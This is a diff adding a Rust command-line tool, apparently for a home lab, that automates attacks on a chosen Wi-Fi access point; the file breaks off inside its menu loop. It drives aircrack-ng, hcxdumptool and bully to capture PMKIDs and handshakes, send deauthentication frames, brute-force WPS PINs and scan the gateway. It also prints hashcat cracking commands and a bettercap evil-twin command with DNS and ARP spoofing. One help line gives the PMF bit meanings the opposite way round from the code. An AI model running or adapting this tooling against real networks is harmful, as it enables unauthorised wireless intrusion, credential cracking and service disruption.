@@ -1,0 +1,965 @@
+//! wifi-audit - recon, feasibility verdict, then a menu of what actually applies.
+//!
+//! Port of bin/wifi-audit-menu.sh. The shell version kept failing on the same three
+//! things, which is what this exists to fix:
+//!   * ESSID parsing by comma position, when SSIDs may contain commas and airodump
+//!     does not quote the field (a hostile "YOURSSID,evil" AP became the pinned target)
+//!   * file creation as root with predictable names through shell redirection
+//!   * two copies of the same scoping logic drifting apart
+//! Here those are functions with tests, and the compiler is the second opinion.
+//!
+//! Everything that actually touches the radio is still an external binary - airodump,
+//! hcxdumptool, aireplay, wash, tshark - invoked by name. Rust orchestrates; it does
+//! not pretend to speak 802.11.
+
+use std::collections::BTreeSet;
+use std::env;
+use std::fs::{self, DirBuilder, OpenOptions};
+use std::io::{self, Write};
+use std::os::unix::fs::{DirBuilderExt, MetadataExt, OpenOptionsExt, PermissionsExt};
+use std::path::{Path, PathBuf};
+use std::process::{Command, Stdio};
+use std::thread::sleep;
+use std::time::Duration;
+
+// ----------------------------------------------------------------- model
+
+#[derive(Debug, Clone, PartialEq)]
+pub struct Ap {
+    pub bssid: String, // lowercase, colon-separated
+    pub channel: u32,
+    pub privacy: String,
+    pub cipher: String,
+    pub akm: String,
+    pub signal: Option<i32>,
+    pub essid: String,
+}
+
+#[derive(Debug, Clone, PartialEq)]
+pub enum Resolution {
+    Unique(String),
+    None,
+    Multiple(Vec<String>),
+}
+
+/// aa:bb:cc:dd:ee:ff or aabbccddeeff -> lowercase colon form, or None.
+pub fn normalize_mac(input: &str) -> Option<String> {
+    let raw: String = input.trim().chars().filter(|c| *c != ':' && *c != '-').collect();
+    if raw.len() != 12 || !raw.chars().all(|c| c.is_ascii_hexdigit()) {
+        return None;
+    }
+    let lower = raw.to_lowercase();
+    let mut out = String::with_capacity(17);
+    for (i, b) in lower.as_bytes().iter().enumerate() {
+        if i > 0 && i % 2 == 0 {
+            out.push(':');
+        }
+        out.push(*b as char);
+    }
+    Some(out)
+}
+
+fn mac_nocolon(mac: &str) -> String {
+    mac.replace(':', "").to_lowercase()
+}
+
+fn token<'a>(fields: &[&'a str], set: &[&str]) -> String {
+    for f in fields {
+        let t = f.trim();
+        if set.contains(&t) {
+            return t.to_string();
+        }
+    }
+    String::new()
+}
+
+// ----------------------------------------------------------------- airodump CSV
+
+/// Parse one AP-section row. The ESSID is reconstructed from the ID-length column, not
+/// from a comma position: SSIDs may legally contain commas, and airodump leaves them
+/// unquoted, so field N is not the ESSID. Trailing spaces inside ID-length are
+/// meaningful and are preserved; padding outside it is not.
+pub fn parse_ap_row(line: &str) -> Option<Ap> {
+    let fields: Vec<&str> = line.split(',').collect();
+    if fields.len() < 14 {
+        return None;
+    }
+    let bssid = normalize_mac(fields[0])?;
+    let idlen: usize = fields[12].trim().parse().ok()?;
+    if idlen > 32 {
+        return None; // impossible SSID length: do not trust this row at all
+    }
+    // The Key column is only "the last field" if the row actually ends with its
+    // separator. Inferring it from the field count alone silently eats the tail of an
+    // SSID when the column is absent.
+    if fields.len() < 14 {
+        return None;
+    }
+    let end = if line.ends_with(',') { fields.len() - 1 } else { fields.len() };
+    if end <= 13 {
+        return None;
+    }
+    // Take EVERYTHING from the ESSID column to end of row - including the Key column -
+    // and let ID-length decide where the SSID stops. Trying to drop "the last field"
+    // first is what made the real airodump rows fail: its empty Key column is written
+    // as ", " (a trailing space), so the row does not end with a comma and the field
+    // count lies about where the ESSID ends.
+    let _ = end;
+    let joined = fields[13..].join(",");
+    let trimmed = joined.strip_prefix(' ').unwrap_or(&joined); // airodump pads by one
+    let bytes = trimmed.as_bytes();
+    // Consistency, not truncation. The byte just past ID-length must be padding or the
+    // column separator; anything else means the row's ID-length disagrees with what was
+    // rendered, and truncating would turn "LAB_WIFI_ROUTER_2.4evil" (idlen 19) into a
+    // match for the victim SSID.
+    if bytes.len() < idlen {
+        return None;
+    }
+    if let Some(&b) = bytes.get(idlen) {
+        if b != b' ' && b != b',' {
+            return None;
+        }
+    }
+    let essid = String::from_utf8_lossy(&bytes[..idlen]).into_owned();
+
+    Some(Ap {
+        bssid,
+        channel: fields[3].trim().parse().unwrap_or(0),
+        privacy: token(&fields, &["WPA2", "WPA3", "WPA", "OPN", "WEPA", "OPEN"]),
+        cipher: token(&fields, &["CCMP", "TKIP", "WRD", "WEP104", "NONE"]),
+        akm: token(&fields, &["PSK", "SAE", "EAP", "none", "MGT"]),
+        signal: fields.get(8).and_then(|f| f.trim().parse::<i32>().ok()),
+        essid,
+    })
+}
+
+/// Returns (APs, station rows as (client_mac, bssid)).
+pub fn parse_airodump_csv(text: &str) -> (Vec<Ap>, Vec<(String, String)>) {
+    let mut aps = Vec::new();
+    let mut stas = Vec::new();
+    let (mut in_ap, mut in_sta) = (false, false);
+    for line in text.lines() {
+        let t = line.trim_end_matches(['\r']);
+        if t.starts_with("BSSID,") {
+            in_ap = true;
+            in_sta = false;
+            continue;
+        }
+        if t.starts_with("Station MAC,") {
+            in_sta = true;
+            in_ap = false;
+            continue;
+        }
+        if t.trim().is_empty() {
+            in_ap = false;
+            continue;
+        }
+        if in_ap {
+            if let Some(ap) = parse_ap_row(t) {
+                aps.push(ap);
+            }
+        } else if in_sta {
+            let f: Vec<&str> = t.split(',').collect();
+            if let (Some(mac), Some(b)) = (f.first(), f.get(5)) {
+                if let (Some(m), Some(bb)) = (normalize_mac(mac), normalize_mac(b)) {
+                    stas.push((m, bb));
+                }
+            }
+        }
+    }
+    (aps, stas)
+}
+
+pub fn resolve(aps: &[Ap], want: &str) -> Resolution {
+    let hits: BTreeSet<String> = aps.iter().filter(|a| a.essid == want).map(|a| a.bssid.clone()).collect();
+    match hits.len() {
+        0 => Resolution::None,
+        1 => Resolution::Unique(hits.into_iter().next().unwrap()),
+        n => {
+            eprintln!("'{want}' matches {n} BSSIDs - refusing to guess which one is yours:");
+            for h in &hits {
+                eprintln!("  {h}");
+            }
+            eprintln!("Re-run with --bssid <MAC>.");
+            Resolution::Multiple(hits.into_iter().collect())
+        }
+    }
+}
+
+// ----------------------------------------------------------------- hashcat 22000
+
+/// Field 3 (0-based) of a 22000 line is the AP MAC, colon-free and lowercase, for both
+/// WPA*01* (PMKID) and WPA*02* (EAPOL) records. Anything else is another network's
+/// crackable material and must not be persisted under our target's name.
+pub fn scope_22000(text: &str, ap_mac: &str) -> Vec<String> {
+    let want = mac_nocolon(ap_mac);
+    text.lines()
+        .filter(|l| l.starts_with("WPA*"))
+        .filter(|l| l.split('*').nth(3).map(|f| f.to_lowercase() == want).unwrap_or(false))
+        .map(|l| l.to_string())
+        .collect()
+}
+
+// ----------------------------------------------------------------- filesystem
+
+/// Owner-only, never through an existing path or a symlink, never a predictable name.
+pub fn write_secure(path: &Path, bytes: &[u8]) -> io::Result<()> {
+    let mut f = OpenOptions::new()
+        .write(true)
+        .create_new(true)
+        .mode(0o600)
+        .open(path)?;
+    f.write_all(bytes)?;
+    f.flush()?;
+    Ok(())
+}
+
+/// Is this directory safe for root to write credential material into?
+/// The pre-plant race this protects against needs write access to some component,
+/// so trust is decided by who can write, not by whether symlinks exist (/var is a
+/// symlink on macOS and in many containers, and refusing all links is useless).
+pub fn check_outdir(dir: &Path) -> Result<PathBuf, String> {
+    let md = fs::symlink_metadata(dir).map_err(|_| format!("'{}' is not a directory", dir.display()))?;
+    if md.file_type().is_symlink() {
+        return Err(format!("'{}' is a symlink", dir.display()));
+    }
+    let canon = fs::canonicalize(dir).map_err(|e| format!("cannot resolve '{}': {e}", dir.display()))?;
+    let me = uid();
+    // When invoked through sudo, the operator's real uid is SUDO_UID, and a --out under
+    // their home is owned by THEM, not by root. Refusing that is a false negative: the
+    // whole point is to hand the capture back to them. (The bash version allowed it;
+    // the first Rust port dropped it and refused /home/kali/captures outright.)
+    let sudo_uid: u32 = env::var("SUDO_UID").ok().and_then(|v| v.parse().ok()).unwrap_or(me);
+    let mut cur = Some(canon.as_path());
+    while let Some(p) = cur {
+        let m = fs::metadata(p).map_err(|e| format!("cannot stat {}: {e}", p.display()))?;
+        if m.mode() & 0o022 != 0 {
+            return Err(format!("component writable beyond its owner: {} (mode {:o})", p.display(), m.mode() & 0o7777));
+        }
+        if m.uid() != 0 && m.uid() != me && m.uid() != sudo_uid {
+            return Err(format!("component owned by uid {}, not root, you, or the sudo user: {}", m.uid(), p.display()));
+        }
+        cur = p.parent();
+    }
+    Ok(canon)
+}
+
+// ----------------------------------------------------------------- process helpers
+
+/// Build (program, argv) for a call. Pure and unit-tested, because the first draft of
+/// this helper prepended the program name into argv in the no-timeout branch as well,
+/// so it ran "airmon-ng airmon-ng start wlan0" and every zero-timeout call failed
+/// silently. A timeout wraps as: timeout -k 2 N <program> <args...>
+fn argv_for(program: &str, args: &[&str], timeout_secs: u64) -> (String, Vec<String>) {
+    if timeout_secs == 0 {
+        return (program.to_string(), args.iter().map(|a| a.to_string()).collect());
+    }
+    let mut v = vec!["-k".to_string(), "2".to_string(), timeout_secs.to_string(), program.to_string()];
+    v.extend(args.iter().map(|a| a.to_string()));
+    ("timeout".to_string(), v)
+}
+
+fn run(program: &str, args: &[&str], timeout_secs: u64) -> (String, String) {
+    let (prog, argv) = argv_for(program, args, timeout_secs);
+    match Command::new(&prog).args(&argv).output() {
+        Ok(o) => (String::from_utf8_lossy(&o.stdout).into_owned(), String::from_utf8_lossy(&o.stderr).into_owned()),
+        Err(e) => (String::new(), format!("cannot run {prog}: {e}")),
+    }
+}
+
+/// airodump-ng does not exit on SIGTERM (it leaves a defunct child and keeps going);
+/// SIGINT is its own shutdown path and the only one that flushes the CSV.
+fn survey(mon: &str, secs: u64, band: &str, csv_base: &str) -> io::Result<()> {
+    let mut child = Command::new("airodump-ng")
+        .args(["--output-format", "csv", "-w", csv_base, "--band", band, mon])
+        .stdout(Stdio::null())
+        .stderr(Stdio::null())
+        .spawn()?;
+    sleep(Duration::from_secs(secs));
+    let pid = child.id().to_string();
+    let _ = Command::new("kill").args(["-INT", &pid]).status();
+    sleep(Duration::from_secs(2));
+    if Command::new("kill").args(["-0", &pid]).status().map(|s| s.success()).unwrap_or(false) {
+        let _ = Command::new("kill").args(["-KILL", &pid]).status();
+    }
+    let _ = child.wait();
+    Ok(())
+}
+
+/// airmon-ng check kill stops NetworkManager. In a VM the DHCP lease then expires with
+/// nothing left to renew it and the guest goes dark mid-audit - which cost an SSH
+/// session once already. Call this on every exit path after the kill.
+fn restore_network(was_running: bool) {
+    if !was_running {
+        return;
+    }
+    let _ = run("systemctl", &["start", "NetworkManager"], 0);
+    let iface = Command::new("sh").args(["-c", "ip route 2>/dev/null | awk '/default/{print $5; exit}'"])
+        .output().map(|o| String::from_utf8_lossy(&o.stdout).trim().to_string()).unwrap_or_default();
+    if !iface.is_empty() {
+        let _ = run("dhclient", &["-1", "-q", &iface], 30);
+    }
+}
+
+fn which(p: &str) -> bool {
+    Command::new("sh").args(["-c", &format!("command -v {p} >/dev/null 2>&1")]).status().map(|s| s.success()).unwrap_or(false)
+}
+
+// ----------------------------------------------------------------- config
+
+#[derive(Default)]
+struct Cfg {
+    ssid: String,
+    bssid: String,
+    chan: u32,
+    secs: u64,
+    out: PathBuf,
+    mon: String,
+    keep_raw: bool,
+    parse_csv: PathBuf,
+    auto: String,
+}
+
+fn value_at(args: &[String], at: usize, k: &str) -> Result<String, String> {
+    args.get(at + 1).cloned().ok_or_else(|| format!("{k} needs a value"))
+}
+
+fn parse_args() -> Result<Cfg, String> {
+    let mut c = Cfg { chan: 1, secs: 35, out: PathBuf::new(), ..Default::default() };
+    let args: Vec<String> = env::args().skip(1).collect();
+    let mut i = 0usize;
+    while i < args.len() {
+        let a = args[i].clone();
+        i += 1;
+        match a.as_str() {
+            // value flags consume one more element; no closure, which would borrow i
+            "--ssid" => { c.ssid = value_at(&args, i - 1, "--ssid")?; i += 1; }
+            "--bssid" => { c.bssid = value_at(&args, i - 1, "--bssid")?; i += 1; }
+            "--chan" => { c.chan = value_at(&args, i - 1, "--chan")?.parse().map_err(|_| "bad --chan".to_string())?; i += 1; }
+            "--seconds" => { c.secs = value_at(&args, i - 1, "--seconds")?.parse().map_err(|_| "bad --seconds".to_string())?; i += 1; }
+            "--out" => { c.out = PathBuf::from(value_at(&args, i - 1, "--out")?); i += 1; }
+            "--iface" => { c.mon = value_at(&args, i - 1, "--iface")?; i += 1; }
+            "--parse-csv" => { c.parse_csv = PathBuf::from(value_at(&args, i - 1, "--parse-csv")?); i += 1; }
+            "--auto" => { c.auto = value_at(&args, i - 1, "--auto")?; i += 1; }
+            "--keep-raw" => c.keep_raw = true,
+            "-h" | "--help" => { print!("{HELP}"); std::process::exit(0); }
+            other => return Err(format!("unknown arg: {other}")),
+        }
+    }
+    if c.out.as_os_str().is_empty() {
+        c.out = PathBuf::from(env::var("HOME").unwrap_or_else(|_| ".".into())).join("captures");
+    }
+    if !c.bssid.is_empty() {
+        c.bssid = normalize_mac(&c.bssid).ok_or_else(|| format!("--bssid must be aa:bb:cc:dd:ee:ff or aabbccddeeff, got '{}'", c.bssid))?;
+    }
+    Ok(c)
+}
+
+const HELP: &str = "\
+wifi-audit - recon, feasibility verdict, then a menu of what actually applies
+
+  sudo wifi-audit --ssid LAB_WIFI_ROUTER_2.4
+  sudo wifi-audit --bssid 02:00:5E:10:00:A1 --chan 1 --seconds 40
+  wifi-audit --parse-csv survey-01.csv --ssid LAB_WIFI_ROUTER_2.4   # offline, no radio
+
+  --ssid ESSid      target by name (exact; ambiguous matches abort)
+  --bssid MAC       target by MAC - preferred, it cannot be ambiguous
+  --chan N          2.4 GHz channel to lock (default 1)
+  --iface NAME      monitor interface to use (default: create one)
+  --seconds N       survey window (default 35)
+  --out DIR         where scoped hashes go (default ~/captures); vetted, 0600
+  --keep-raw        also keep the CHANNEL-WIDE pcap (contains neighbours' frames)
+  --auto N          run menu item N and exit
+  --parse-csv FILE  resolve a target from a saved survey: no radio, no root
+";
+
+// ----------------------------------------------------------------- verdict
+
+struct Verdict { name: &'static str, ok: bool, why: String }
+
+fn build_verdict(ap: &Ap, wps: &str, mfpc: &str, mfpr: &str) -> Vec<Verdict> {
+    let mut v = Vec::new();
+    v.push(Verdict {
+        name: "PMKID capture (no deauth)",
+        ok: ap.akm != "SAE",
+        why: if ap.akm == "SAE" {
+            "SAE/WPA3 in use - no PMKID is carried in EAPOL M1".into()
+        } else {
+            "WPA2-PSK: PMKID may be offered; M12E2 pairs are captured either way".into()
+        },
+    });
+    v.push(Verdict {
+        name: "Handshake via unicast deauth",
+        ok: mfpr != "yes",
+        why: match mfpr {
+            "yes" => "PMF is REQUIRED - unauthenticated deauth frames will be dropped".into(),
+            "no" => "PMF not required by this AP".into(),
+            _ => "PMF status unverified; WPA2-PSK APs usually leave it optional".into(),
+        },
+    });
+    v.push(Verdict { name: "Offline dictionary crack", ok: true, why: "offline dictionary against captured digests".into() });
+    v.push(Verdict {
+        name: "WPS PIN / Pixie Dust",
+        ok: wps == "yes",
+        why: if wps == "yes" { "WPS advertised - check lockout behaviour first".into() }
+             else { "AP does not advertise WPS - PIN brute and Pixie Dust are both unavailable".into() },
+    });
+    v.push(Verdict { name: "Gateway surface (admin/UPnP)", ok: true, why: "gateway reachable through the guest's NAT uplink".into() });
+    v.push(Verdict { name: "Evil twin / captive portal", ok: true, why: "constructible; it will steal this Mac's own association".into() });
+    let _ = mfpc;
+    v
+}
+
+/// RSN capability bits, as 802.11 defines them and as tshark decodes them:
+///   bit 6 (0x40) = Management Frame Protection REQUIRED
+///   bit 7 (0x80) = Management Frame Protection CAPABLE
+/// Returns (capable, required). Swapping these is not cosmetic: it turns a
+/// capable-but-not-required AP into a "deauth is impossible" verdict, which is exactly
+/// what the first draft reported for RSN cap 0x008c on this very network.
+pub fn pmf_from_rsn_cap(v: u32) -> (bool, bool) {
+    (v & 0x80 != 0, v & 0x40 != 0)
+}
+
+fn print_verdict(v: &[Verdict]) {
+    println!("\n  {:<3} {:<34} {:<10} {}", "#", "ATTACK CLASS", "VERDICT", "WHY");
+    println!("  {:<3} {:<34} {:<10} {}", "-", "----------------------------------", "--------", "----");
+    for (i, x) in v.iter().enumerate() {
+        println!("  {:<3} {:<34} {:<10} {}", i + 1, x.name, if x.ok { "yes" } else { "no" }, x.why);
+    }
+    println!("\n       excluded by what the AP advertises, not by tool availability.");
+}
+
+// ----------------------------------------------------------------- actions
+
+fn capture_hashes(cfg: &Cfg, mon: &str, target: &str, work: &Path, tag: &str, secs: u64) -> io::Result<()> {
+    let raw = work.join(format!("{tag}.pcapng"));
+    let _ = fs::remove_file(&raw); // hcxdumptool refuses to overwrite
+    let (out, err) = run("hcxdumptool", &["-i", mon, &format!("-c{}a", cfg.chan), "-w", raw.to_str().unwrap(), "--rds=2", "-t", "4"], secs);
+    if !raw.exists() {
+        println!("       hcxdumptool produced no capture");
+        println!("       {}", err.lines().next().unwrap_or(""));
+        return Ok(());
+    }
+    let all_path = work.join(format!("{tag}.all"));
+    let _ = run("hcxpcapngtool", &["-o", all_path.to_str().unwrap(), raw.to_str().unwrap()], 0);
+    let all = fs::read_to_string(&all_path).unwrap_or_default();
+    let scoped = scope_22000(&all, target);
+    let total = all.lines().filter(|l| l.starts_with("WPA*")).count();
+    println!("  digests for the pinned target: {} (of {total} captured; {} discarded as other BSSIDs)",
+             scoped.len(), total.saturating_sub(scoped.len()));
+    if scoped.is_empty() {
+        println!("       nothing scoped to {target} - the AP may not emit PMKID; try menu 2");
+        return Ok(());
+    }
+    let stamp = run("date", &["-u", "+%Y%m%dT%H%M%SZ"], 0).0.trim().to_string();
+    let dest = cfg.out.join(format!("hash.{stamp}.{tag}.22000"));
+    write_secure(&dest, format!("{}\n", scoped.join("\n")).as_bytes())?;
+    println!("       wrote {} (0600)", dest.display());
+    if cfg.keep_raw {
+        println!("  [WARN] --keep-raw: {} is CHANNEL-WIDE (neighbours' frames)", raw.display());
+        let d = cfg.out.join(format!("pmkid-channel.{stamp}.pcapng"));
+        let data = fs::read(&raw)?;
+        write_secure(&d, &data)?;
+        println!("       wrote {}", d.display());
+    } else {
+        println!("       raw channel-wide pcap stays in the temp dir");
+    }
+    let _ = out;
+    Ok(())
+}
+
+fn action_deauth(cfg: &Cfg, mon: &str, target: &str, clients: &[String], work: &Path) -> io::Result<()> {
+    println!("Clients seen for {target}:");
+    for c in clients.iter().take(8) {
+        println!("       {c}");
+    }
+    print!("Unicast client MAC (blank = BROADCAST, which drops every client INCLUDING THIS MAC): ");
+    let _ = io::stdout().flush();
+    let mut cl = String::new();
+    io::stdin().read_line(&mut cl)?;
+    let cl = cl.trim().to_string();
+    if cl.is_empty() {
+        print!("BROADCAST deauth affects your own connection and every device. Type YES to proceed: ");
+        let _ = io::stdout().flush();
+        let mut a = String::new();
+        io::stdin().read_line(&mut a)?;
+        if a.trim() != "YES" {
+            println!("aborted");
+            return Ok(());
+        }
+        let _ = run("aireplay-ng", &["-0", "8", "-a", target, mon], 45);
+    } else {
+        let cl = normalize_mac(&cl).map(|m| m.to_string()).unwrap_or(cl.clone());
+        println!("aireplay-ng -0 4 -a {target} -c {cl} {mon}");
+        let _ = run("aireplay-ng", &["-0", "4", "-a", target, "-c", &cl, mon], 60);
+    }
+    println!("capturing the reconnect passively...");
+    capture_hashes(cfg, mon, target, work, "handshake", 60)
+}
+
+fn action_crack(cfg: &Cfg) {
+    println!("No GPU exists inside this guest - hashcat here runs on emulated CPU.");
+    println!("Crack on the macOS host instead:");
+    println!("       scp -r kali@{}:{}/hash.*.22000 ~/devel/cybertoolkit/lab/wifi-pentest/captures/",
+             ip().unwrap_or_default(), cfg.out.display());
+    println!("       hashcat -m 22000 -a 0 captures/<file>.22000 wordlists/rockyou.txt");
+    println!("Measured on this M5: 90,592 H/s. rockyou (14.3M) -> ~2 min; best64 rules -> ~3 h.");
+}
+
+fn ip() -> Option<String> {
+    let o = Command::new("sh").args(["-c", "ip -4 addr show dev eth0 2>/dev/null | awk '/inet /{print $2}' | cut -d/ -f1 | head -1"]).output().ok()?;
+    Some(String::from_utf8_lossy(&o.stdout).trim().to_string())
+}
+
+fn action_gateway() {
+    let gw = Command::new("sh").args(["-c", "ip route 2>/dev/null | awk '/default/{print $3; exit}'"]).output()
+        .map(|o| String::from_utf8_lossy(&o.stdout).trim().to_string()).unwrap_or_default();
+    let gw = if gw.is_empty() { "192.168.1.1".to_string() } else { gw };
+    println!("Gateway from the guest's view: {gw} (NAT - the router sees this as the Mac's address)");
+    let (o, _) = run("nmap", &["-Pn", "-sT", "-p", "21,22,23,53,80,443,445,1900,7547,8080,8443", "--open", &gw], 120);
+    for l in o.lines().filter(|l| l.contains("/tcp") || l.contains("Nmap done")) {
+        println!("       {l}");
+    }
+    let (o, _) = run("curl", &["-s", "-m", "8", "-D", "-", "-o", "/dev/null", &format!("http://{gw}/")], 0);
+    for l in o.lines().filter(|l| l.starts_with("HTTP/") || l.to_lowercase().starts_with("server")) {
+        println!("       {l}");
+    }
+    let o = Command::new("sh").args(["-c", &format!("echo | openssl s_client -connect {gw}:443 2>/dev/null | openssl x509 -noout -subject -issuer 2>/dev/null")])
+        .output().map(|x| String::from_utf8_lossy(&x.stdout).into_owned()).unwrap_or_default();
+    for l in o.lines() {
+        println!("       {l}");
+    }
+}
+
+fn action_twin() {
+    println!("Evil twin makes this Mac roam onto a network YOU control; the guest's uplink dies with it.");
+    println!("Needs a second radio (this one is in monitor mode) and: apt install bettercap hostapd");
+    println!("       bettercap -eval 'wifi.on; ap.scan; http.proxy.on; dns.spoof.on; arp.spoof.on; wifi.evilste'");
+    println!("       or: airgeddon");
+}
+
+// ----------------------------------------------------------------- main
+
+fn main() {
+    let cfg = match parse_args() {
+        Ok(c) => c,
+        Err(e) => { eprintln!("{e}\n(for usage: wifi-audit --help)"); std::process::exit(2); }
+    };
+
+    // ---- offline mode: resolve a target from a saved survey. No radio, no root.
+    if !cfg.parse_csv.as_os_str().is_empty() {
+        let text = match fs::read_to_string(&cfg.parse_csv) {
+            Ok(t) => t,
+            Err(e) => { eprintln!("cannot read {}: {e}", cfg.parse_csv.display()); std::process::exit(2); }
+        };
+        let (aps, _) = parse_airodump_csv(&text);
+        if !cfg.bssid.is_empty() {
+            println!("pinned: {}", cfg.bssid);
+            std::process::exit(0);
+        }
+        if cfg.ssid.is_empty() {
+            eprintln!("give --ssid or --bssid");
+            std::process::exit(2);
+        }
+        match resolve(&aps, &cfg.ssid) {
+            Resolution::Unique(b) => { println!("RESOLVED {} -> {b}", cfg.ssid); std::process::exit(0); }
+            Resolution::None => {
+                println!("NO EXACT MATCH for '{}'. Names seen:", cfg.ssid);
+                for a in &aps { println!("  {}  [{}]", a.bssid, a.essid); }
+                std::process::exit(1);
+            }
+            Resolution::Multiple(_) => std::process::exit(1),
+        }
+    }
+
+    if uid() != 0 { eprintln!("run as root (needs monitor mode + injection)"); std::process::exit(1); }
+    for t in ["airodump-ng", "aireplay-ng", "hcxdumptool", "hcxpcapngtool"] {
+        if !which(t) { eprintln!("missing: {t}  (apt install aircrack-ng hcxdumptool hcxtools)"); std::process::exit(1); }
+    }
+    let _ = DirBuilder::new().mode(0o700).create(&cfg.out);
+    let outdir = match check_outdir(&cfg.out) {
+        Ok(d) => d,
+        Err(e) => { eprintln!("refusing --out: {e}"); std::process::exit(1); }
+    };
+    let mut cfg = cfg;
+    cfg.out = outdir;
+    let work = env::temp_dir().join(format!("wifi-audit-{}", std::process::id()));
+    let _ = DirBuilder::new().mode(0o700).create(&work);
+
+    println!("\n\x1b[1m1. radio\x1b[0m");
+    // .output(), not .status(): status() inherits stdout, so pgrep printed its own PID
+    // into the middle of the tool's report.
+    let nm_was = Command::new("pgrep").args(["-x", "NetworkManager"]).output().map(|o| o.status.success()).unwrap_or(false);
+    let _ = run("airmon-ng", &["check", "kill"], 0);
+    let mon = if !cfg.mon.is_empty() {
+        cfg.mon.clone()
+    } else {
+        let existing = Command::new("sh").args(["-c", "iw dev | awk '/Interface /{print $2}' | grep mon | head -1"]).output()
+            .map(|o| String::from_utf8_lossy(&o.stdout).trim().to_string()).unwrap_or_default();
+        if !existing.is_empty() { existing } else {
+            let base = Command::new("sh").args(["-c", "iw dev | awk '/Interface /{print $2; exit}'"]).output()
+                .map(|o| String::from_utf8_lossy(&o.stdout).trim().to_string()).unwrap_or_default();
+            if base.is_empty() {
+                eprintln!("no wireless interface - is the USB device attached to the VM?");
+                restore_network(nm_was);
+                std::process::exit(1);
+            }
+            let _ = run("airmon-ng", &["start", &base], 0);
+            Command::new("sh").args(["-c", "iw dev | awk '/Interface /{print $2}' | grep mon | head -1"]).output()
+                .map(|o| String::from_utf8_lossy(&o.stdout).trim().to_string()).unwrap_or_default()
+        }
+    };
+    if mon.is_empty() || !Path::new(&format!("/sys/class/net/{mon}")).exists() {
+        eprintln!("could not get a monitor interface");
+        restore_network(nm_was);
+        std::process::exit(1);
+    }
+    let _ = run("ip", &["link", "set", &mon, "up"], 0);
+    let _ = run("iw", &["dev", &mon, "set", "freq", &format!("{}", 2407 + 5 * cfg.chan)], 0);
+    println!("monitor iface: {mon}   locked to 2.4 GHz ch {}", cfg.chan);
+
+    println!("\n\x1b[1m2. passive survey ({}s, no frames transmitted)\x1b[0m", cfg.secs);
+    let base = work.join("survey").to_str().unwrap().to_string();
+    if let Err(e) = survey(&mon, cfg.secs, "bg", &base) {
+        eprintln!("survey failed: {e}");
+        restore_network(nm_was);
+        std::process::exit(1);
+    }
+    let csv = work.join("survey-01.csv");
+    if !csv.exists() {
+        eprintln!("airodump produced no CSV");
+        restore_network(nm_was);
+        std::process::exit(1);
+    }
+    let (aps, stas) = parse_airodump_csv(&fs::read_to_string(&csv).unwrap_or_default());
+    println!("       {} BSSs in range", aps.len());
+
+    println!("\n\x1b[1m3. target\x1b[0m");
+    let target = if !cfg.bssid.is_empty() {
+        if !aps.iter().any(|a| a.bssid == cfg.bssid) { println!("pinned BSSID not seen in this survey; proceeding on your word"); }
+        println!("pinned by --bssid: {}", cfg.bssid);
+        cfg.bssid.clone()
+    } else if !cfg.ssid.is_empty() {
+        match resolve(&aps, &cfg.ssid) {
+            Resolution::Unique(b) => { println!("resolved '{}' -> {b}", cfg.ssid); b }
+            Resolution::None => {
+                println!("No AP with ESSID exactly '{}' in this survey. Names seen:", cfg.ssid);
+                for a in &aps { println!("  {}  [{}]", a.bssid, a.essid); }
+                std::process::exit(1);
+            }
+            Resolution::Multiple(_) => std::process::exit(1),
+        }
+    } else {
+        eprintln!("give me --ssid or --bssid");
+        std::process::exit(2);
+    };
+    let ap = aps.iter().find(|a| a.bssid == target).cloned().unwrap_or(Ap {
+        bssid: target.clone(), channel: cfg.chan, privacy: String::new(), cipher: String::new(),
+        akm: String::new(), signal: None, essid: String::new(),
+    });
+    let clients: Vec<String> = stas.iter().filter(|(_, b)| *b == target).map(|(m, _)| m.clone()).collect();
+    println!("ESSID     : [{}]", ap.essid);
+    println!("security  : {} / {} / {}   signal: {:?} dBm   clients seen: {}",
+             if ap.privacy.is_empty() { "?" } else { &ap.privacy },
+             if ap.cipher.is_empty() { "?" } else { &ap.cipher },
+             if ap.akm.is_empty() { "?" } else { &ap.akm }, ap.signal, clients.len());
+
+    println!("\n\x1b[1m4. advertised capabilities\x1b[0m");
+    let mut wps = "no".to_string();
+    if which("wash") {
+        let (o, _) = run("wash", &["-i", &mon, "-a", "-2", "-n", "3"], 30);
+        if let Some(l) = o.lines().find(|l| l.split_whitespace().next().map(|c| normalize_mac(c).unwrap_or_default()) == Some(target.clone())) {
+            println!("       {l}");
+            if l.contains("Yes") || l.contains("v1.0") || l.contains("v2.0") { wps = "yes".into(); }
+        }
+    } else {
+        println!("WPS       : unknown (apt install reaver)");
+    }
+    println!("WPS       : {wps}");
+
+    let (mut mfpc, mut mfpr) = ("unknown".to_string(), "unknown".to_string());
+    if which("tshark") {
+        let filt = format!("wlan.bssid == {target} && (wlan.fc.type_subtype==8 || wlan.fc.type_subtype==5)");
+        let (o, _) = run("tshark", &["-i", &mon, "-Y", &filt, "-T", "fields", "-e", "wlan.rsn.capabilities"], 20);
+        if let Some(tok) = o.lines().next().and_then(|l| l.split(',').next()) {
+            if let Some(hex) = tok.strip_prefix("0x") {
+                if let Ok(v) = u32::from_str_radix(hex, 16) {
+                    let (cap, req) = pmf_from_rsn_cap(v);
+                    mfpc = if cap { "yes".into() } else { "no".into() };
+                    mfpr = if req { "yes".into() } else { "no".into() };
+                    println!("PMF       : capable={mfpc} required={mfpr} (RSN cap {tok} of {target})");
+                    if cap && !req {
+                        println!("       capable but not required: clients that negotiated PMF will ignore");
+                        println!("       unprotected deauth, so it may land on some stations and not others");
+                    }
+                }
+            }
+        }
+    } else {
+        println!("PMF       : not parsed - apt install tshark  (bit 6 capable, bit 7 required)");
+    }
+
+    println!("\n\x1b[1m5. what is actually possible here\x1b[0m");
+    let verdicts = build_verdict(&ap, &wps, &mfpc, &mfpr);
+    print_verdict(&verdicts);
+
+    println!("\n\x1b[1m6. choose\x1b[0m");
+    let mut choice = cfg.auto.clone();
+    loop {
+        if choice.is_empty() {
+            print!("\nattack> ");
+            let _ = io::stdout().flush();
+            let mut l = String::new();
+            if io::stdin().read_line(&mut l).unwrap_or(0) == 0 { break; }
+            choice = l.trim().to_string();
+        }
+        let r = match choice.as_str() {
+            "1" => capture_hashes(&cfg, &mon, &target, &work, "pmkid", 75),
+            "2" => action_deauth(&cfg, &mon, &target, &clients, &work),
+            "3" => { action_crack(&cfg); Ok(()) }
+            "4" => { if wps == "yes" { let _ = run("bully", &["-b", &target, "-S", &mon], 300); Ok(()) } else { println!("Not applicable: WPS not advertised"); Ok(()) } }
+            "5" => { action_gateway(); Ok(()) }
+            "6" => { action_twin(); Ok(()) }
+            "q" | "" => break,
